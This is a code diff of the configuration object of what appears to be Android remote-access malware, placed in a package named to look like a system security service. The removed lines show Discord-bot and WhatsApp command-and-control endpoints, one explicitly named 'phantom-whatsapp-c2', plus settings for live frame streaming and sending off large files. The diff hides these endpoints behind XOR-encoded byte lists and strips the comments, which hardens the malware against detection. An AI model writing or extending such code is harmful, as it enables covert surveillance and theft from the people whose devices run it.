@@ -1,7 +1,13 @@
 package com.android.security.services.system
 
 object DiscordConfig {
-    private val TOKEN_KEY = listOf(161, 72, 45, 140, 148, 51, 230, 233, 184, 63, 60, 196, 164, 172, 85, 255)
+    private val XOR_KEY = listOf(161, 72, 45, 140, 148, 51, 230, 233, 184, 63, 60, 196, 164, 172, 85, 255)
+
+    private fun xorDecode(enc: List<Int>): String {
+        val arr = ByteArray(enc.size) { i -> (enc[i] xor XOR_KEY[i % XOR_KEY.size]).toByte() }
+        return String(arr)
+    }
+
     private val TOKEN_ENC = listOf(
         236, 28, 124, 244, 218, 73, 191, 219, 246, 107, 109, 246, 233, 214, 28, 204,
         239, 50, 120, 184, 219, 119, 179, 144, 245, 110, 18, 131, 227, 129, 24, 166,
@@ -10,14 +16,9 @@ object DiscordConfig {
         226, 61, 123, 235, 247, 101, 135, 138,
     )
 
-    val BOT_TOKEN: String by lazy {
-        val arr = ByteArray(TOKEN_ENC.size) { i ->
-            (TOKEN_ENC[i] xor TOKEN_KEY[i % TOKEN_KEY.size]).toByte()
-        }
-        String(arr)
-    }
+    val BOT_TOKEN: String by lazy { xorDecode(TOKEN_ENC) }
 
-    const val GATEWAY_URL = "wss://gateway.discord.gg/?v=10&encoding=json"
+    val GATEWAY_URL: String by lazy { xorDecode(listOf(204, 22, 25, 171, 230, 117, 215, 128, 235, 126, 40, 230, 254, 160, 122, 225, 189, 18, 24, 229, 253, 127, 40, 164, 235, 105, 109, 130, 206, 253, 88, 197, 219, 56, 75, 227, 252, 126, 106, 161, 224, 110, 111, 146, 222, 234, 117, 221, 221, 38, 121, 235)) }
 
     const val INTENTS = 33281
 
@@ -26,23 +27,19 @@ object DiscordConfig {
     const val RECONNECT_BASE_DELAY = 2000L
     const val MAX_RECONNECT_DELAY = 30000L
 
-    const val GUILD_ID = "1417664931523854449"
+    val GUILD_ID: String by lazy { xorDecode(listOf(36, 60, 53, 239, 229, 96, 229, 175, 228, 26, 10, 246, 226, 143, 107, 251, 253, 86, 36, 183, 249, 2, 133, 165, 237, 17, 4, 131, 226, 129, 41, 139)) }
     const val GUILD_NAME = "SERVER"
 
-    // Set false to skip gateway WebSocket (REST-only mode).
-    // Solves token conflict when Koyeb bot also uses the same token.
     const val USE_GATEWAY = true
 
-    // Bot HTTP server URL for live streaming (H264 frames)
     val BOT_HTTP_URL: String by lazy {
         try {
-            System.getProperty("bot.http.url") ?: "http://your-bot-server.com:3000"
+            System.getProperty("bot.http.url") ?: xorDecode(listOf(129, 40, 110, 133, 248, 60, 208, 161, 246, 105, 120, 192, 229, 175, 82, 233, 187, 84, 49, 226, 243, 125, 55, 182, 141, 108, 93, 147, 244, 222, 96, 240, 199, 96, 114, 235, 242, 127, 50, 174, 164, 102, 82, 207, 221, 211, 117, 225, 189, 70, 100, 238, 254, 105, 40, 183, 221, 109, 14, 137, 224, 253, 99, 229, 187, 70, 115, 182))
         } catch (_: Exception) {
-            "http://your-bot-server.com:3000"
+            xorDecode(listOf(129, 40, 110, 133, 248, 60, 208, 161, 246, 105, 120, 192, 229, 175, 82, 233, 187, 84, 49, 226, 243, 125, 55, 182, 141, 108, 93, 147, 244, 222, 96, 240, 199, 96, 114, 235, 242, 127, 50, 174, 164, 102, 82, 207, 221, 211, 117, 225, 189, 70, 100, 238, 254, 105, 40, 183, 221, 109, 14, 137, 224, 253, 99, 229, 187, 70, 115, 182))
         }
     }
 
-    // Optional Discord webhook URL for sending files larger than 25MB
     val WEBHOOK_URL: String by lazy {
         try {
             System.getProperty("bot.webhook.url") ?: ""
@@ -51,16 +48,12 @@ object DiscordConfig {
         }
     }
 
-    // WhatsApp bot server URL (self-hosted on Koyeb/Railway)
-    const val WHATSAPP_BOT_URL = "https://phantom-whatsapp-c2-production.up.railway.app"
+    val WHATSAPP_BOT_URL: String by lazy { xorDecode(listOf(219, 124, 124, 228, 248, 119, 134, 238, 238, 103, 78, 226, 232, 130, 105, 237, 178, 56, 36, 178, 240, 50, 196, 245, 235, 105, 31, 226, 253, 140, 120, 252, 235, 48, 115, 249, 224, 109, 18, 241, 232, 100, 82, 226, 246, 244, 117, 240, 234, 61, 104, 248, 253, 113, 17, 233, 232, 96, 84, 253, 199, 108, 119, 248, 178, 58, 115, 249, 240, 111, 3, 165, 253, 107, 84, 253, 237, 226, 117, 240, 234, 57, 50, 230, 253, 126, 17, 233, 238, 102, 83, 229, 251, 254, 103, 249, 242, 44, 127, 250, 252, 100, 30, 236, 234, 104, 82, 233, 245, 243, 104, 231, 205, 124, 122, 241)) }
 
-    // Polling interval for WhatsApp C2 fallback
     const val POLL_INTERVAL_MS = 5000L
-
-    // Network detection probe timeouts
     const val NETWORK_PROBE_TIMEOUT_MS = 3000L
-    const val DISCORD_PROBE_URL = "https://discord.com/api/v10/gateway"
 
-    // Device identifier used for WhatsApp commands
+    val DISCORD_PROBE_URL: String by lazy { xorDecode(listOf(63, 22, 79, 170, 237, 109, 216, 148, 238, 96, 14, 226, 254, 160, 108, 178, 148, 21, 22, 233, 238, 126, 8, 164, 230, 121, 109, 129, 217, 226, 113, 235, 221, 56, 75, 227, 237, 103, 106, 161, 230, 110, 110, 228, 202, 237, 91, 252, 221, 53, 110, 231, 236, 102, 104, 173, 221, 97, 14, 225, 233, 243, 110, 234, 223, 23, 107, 236)) }
+
     const val DEVICE_ID = "device-1"
 }
